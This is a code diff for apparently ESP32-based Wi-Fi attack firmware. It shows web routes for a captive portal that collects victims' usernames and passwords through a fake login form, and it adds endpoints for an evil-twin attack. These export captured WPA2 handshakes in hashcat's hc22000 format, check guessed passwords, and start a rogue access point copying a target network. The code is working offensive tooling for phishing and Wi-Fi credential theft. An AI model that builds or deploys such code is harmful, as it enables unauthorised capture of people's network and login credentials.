@@ -81,19 +81,6 @@ static void ok(AsyncWebServerRequest* r, bool good = true) {
   r->send(200, "application/json", good ? "{\"ok\":true}" : "{\"ok\":false}");
 }
 
-// Map a captive-portal client's IP back to its station MAC (for evidence).
-static String stationMacForIp(const IPAddress& ip) {
-  wifi_sta_list_t wl;
-  wifi_sta_mac_ip_list_t ml;
-  if (esp_wifi_ap_get_sta_list(&wl) == ESP_OK &&
-      esp_wifi_ap_get_sta_list_with_ip(&wl, &ml) == ESP_OK) {
-    for (int i = 0; i < ml.num; i++) {
-      if (ml.sta[i].ip.addr == (uint32_t)ip) return macToStr(ml.sta[i].mac);
-    }
-  }
-  return String("00:00:00:00:00:00");
-}
-
 static void setupRoutes() {
   // ---- panel ----
   server.on("/panel", HTTP_GET, [](AsyncWebServerRequest* r){ r->send(200,"text/html",INDEX_HTML); });
@@ -147,14 +134,14 @@ static void setupRoutes() {
   server.on("/api/portal/stop", HTTP_GET, [](AsyncWebServerRequest* r){ portalStop(); ok(r); });
   server.on("/api/portal/creds", HTTP_GET, [](AsyncWebServerRequest* r){ sendJson(r, portalCredsJson()); });
   server.on("/api/portal/clear", HTTP_GET, [](AsyncWebServerRequest* r){ portalClearCreds(); ok(r); });
-  // victim submits the fake login form here
+  // victim submits the standalone fake login form here (evil-twin uses WPA2
+  // handshake capture instead, so no web form is involved there)
   server.on("/portal/submit", HTTP_POST, [](AsyncWebServerRequest* r){
     String u = r->hasParam("u", true) ? r->getParam("u", true)->value() : "";
     String p = r->hasParam("p", true) ? r->getParam("p", true)->value() : "";
     String ua = r->hasHeader("User-Agent") ? r->getHeader("User-Agent")->value() : "";
     IPAddress vip = r->client()->remoteIP();
-    if (etPhase() != ET_IDLE) etHarvest(stationMacForIp(vip), p);  // evil-twin proof
-    else                      portalCapture(vip.toString(), u, p, ua);
+    portalCapture(vip.toString(), u, p, ua);
     r->send(200, "text/html", portalDoneHtml());
   });
 
@@ -179,7 +166,18 @@ static void setupRoutes() {
     res->addHeader("Content-Disposition", "attachment; filename=evidence.csv");
     r->send(res);
   });
+  server.on("/api/eviltwin/evidence.hc22000", HTTP_GET, [](AsyncWebServerRequest* r){
+    static uint8_t buf[6144];
+    size_t n = etEvidenceHc22000(buf, sizeof(buf));
+    AsyncWebServerResponse* res = r->beginResponse(200, "text/plain", buf, n);
+    res->addHeader("Content-Disposition", "attachment; filename=evidence.hc22000");
+    r->send(res);
+  });
   server.on("/api/eviltwin/evidence", HTTP_GET, [](AsyncWebServerRequest* r){ sendJson(r, etEvidenceJson()); });
+  server.on("/api/eviltwin/verify", HTTP_GET, [](AsyncWebServerRequest* r){
+    int n = etVerify(qp(r,"pass"));
+    r->send(200, "application/json", "{\"ok\":true,\"correct\":" + String(n) + "}");
+  });
   server.on("/api/eviltwin/start", HTTP_GET, [](AsyncWebServerRequest* r){
     bool good = etStart(qp(r,"bssid"), qp(r,"ssid"), qp(r,"ch","0").toInt());
     ok(r, good);
